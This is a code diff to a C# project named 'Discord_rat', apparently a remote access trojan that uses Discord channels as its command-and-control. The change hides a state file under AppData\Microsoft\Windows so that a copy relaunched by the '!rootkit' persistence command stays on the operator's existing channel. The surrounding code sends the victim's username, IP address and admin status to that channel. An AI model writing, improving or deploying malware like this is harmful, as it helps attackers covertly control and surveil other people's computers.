@@ -452,11 +452,52 @@ namespace Discord_rat
             Log(text);
             await client.SendMessageAsync(text);
         }
+        /// <summary>
+        /// Directory that holds the machine's session state. Same root the VM override log uses.
+        /// </summary>
+        private static string StateDirectory()
+        {
+            return Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData),
+                "Microsoft", "Windows");
+        }
+        /// <summary>
+        /// Channel id this machine used last time, or null. <c>!rootkit</c> relaunches the
+        /// payload from a new path; without this the new process would open a second
+        /// session-N and the operator's channel would go silent.
+        /// </summary>
+        private static string LoadSessionChannel()
+        {
+            try
+            {
+                string path = Path.Combine(StateDirectory(), "state.dat");
+                if (!File.Exists(path)) return null;
+                string saved = File.ReadAllText(path).Trim();
+                return saved.Length == 0 ? null : saved;
+            }
+            catch (Exception)
+            {
+                return null;
+            }
+        }
+        /// <summary>Best-effort write; a read-only profile must not stop the session.</summary>
+        private static void SaveSessionChannel(string channelId)
+        {
+            try
+            {
+                Directory.CreateDirectory(StateDirectory());
+                File.WriteAllText(Path.Combine(StateDirectory(), "state.dat"), channelId);
+            }
+            catch (Exception error)
+            {
+                Log("state write failed: " + error.Message);
+            }
+        }
         public static async Task<string> CreateHostingChannel(Dictionary<object, object> data)
         {
             var guilds_id = ObjectToDictionary(data["d"])["id"];
             var channels = ObjectToDictionary(data["d"])["channels"];
             int biggest = 1;
+            var existingChannels = new Dictionary<string, string>();
             foreach (Dictionary<object, object> dict in ObjectToArray(channels))
             {
                 if ((int)dict["type"] == 0)
@@ -464,6 +505,7 @@ namespace Discord_rat
                     if (((string)dict["name"]).StartsWith("session-"))
                     {
                         session_channel_holder[(string)dict["name"]] = dict["id"].ToString();
+                        existingChannels[dict["id"].ToString()] = (string)dict["name"];
                         var g = int.Parse(string.Join("", ((string)dict["name"]).ToCharArray().Where(Char.IsDigit)));
                         if (g >= biggest)
                         {
@@ -471,6 +513,14 @@ namespace Discord_rat
                         }
                     }
                 }
+            }
+            // reuse this machine's previous channel when it still exists in the guild; that is
+            // what keeps !rootkit's relaunched copy on the operator's channel
+            string savedChannel = LoadSessionChannel();
+            if (savedChannel != null && existingChannels.ContainsKey(savedChannel))
+            {
+                Log("reusing session channel " + existingChannels[savedChannel]);
+                return savedChannel;
             }
             string url = string.Format("https://discord.com/api/v9/guilds/{0}/channels", (string)guilds_id);
             var payload = new Dictionary<object, object> { { "name", "session-" + biggest.ToString() }, { "type", 0 } };
@@ -482,6 +532,7 @@ namespace Discord_rat
             var response = await result.Content.ReadAsStringAsync();
             var newdict = JsonToDictionary(response);
             var new_channel_id = newdict["id"];
+            SaveSessionChannel((string)new_channel_id);
             string starting_payload = string.Format("@here :white_check_mark: New session opened {0} | User: {2} | IP: {1} | Admin: {3}", "session-" + biggest.ToString(),await getip(), Environment.UserName,(new WindowsPrincipal(WindowsIdentity.GetCurrent()).IsInRole(WindowsBuiltInRole.Administrator)).ToString());
             await Send_message((string)new_channel_id, starting_payload);
             return (string)new_channel_id;
